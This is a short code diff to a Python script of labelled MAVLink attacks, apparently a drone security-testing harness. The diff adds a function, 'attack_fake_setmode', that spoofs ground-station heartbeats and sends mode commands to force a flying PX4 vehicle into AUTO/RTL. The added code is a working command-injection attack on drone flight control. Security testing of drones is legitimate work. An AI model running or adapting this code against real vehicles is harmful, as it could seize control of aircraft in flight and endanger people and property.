@@ -33,7 +33,17 @@ def attack_spoof_gcs(m):
         time.sleep(0.2)
 
 
-ATTACKS = {"foreign_id": attack_foreign_id, "spoof_gcs": attack_spoof_gcs}
+def attack_fake_setmode(m):
+    """A3: force a mode change (AUTO/RTL) while the vehicle is flying."""
+    AUTO_RTL = 0x05040000  # PX4 custom_mode for AUTO/RTL
+    base = mavutil.mavlink.MAV_MODE_FLAG_CUSTOM_MODE_ENABLED
+    for _ in range(5):
+        m.mav.heartbeat_send(6, 8, 0, 0, 4)
+        m.mav.set_mode_send(1, base, AUTO_RTL)
+        time.sleep(0.3)
+
+
+ATTACKS = {"foreign_id": attack_foreign_id, "spoof_gcs": attack_spoof_gcs, "fake_setmode": attack_fake_setmode}
 
 if __name__ == "__main__":
     ap = argparse.ArgumentParser()
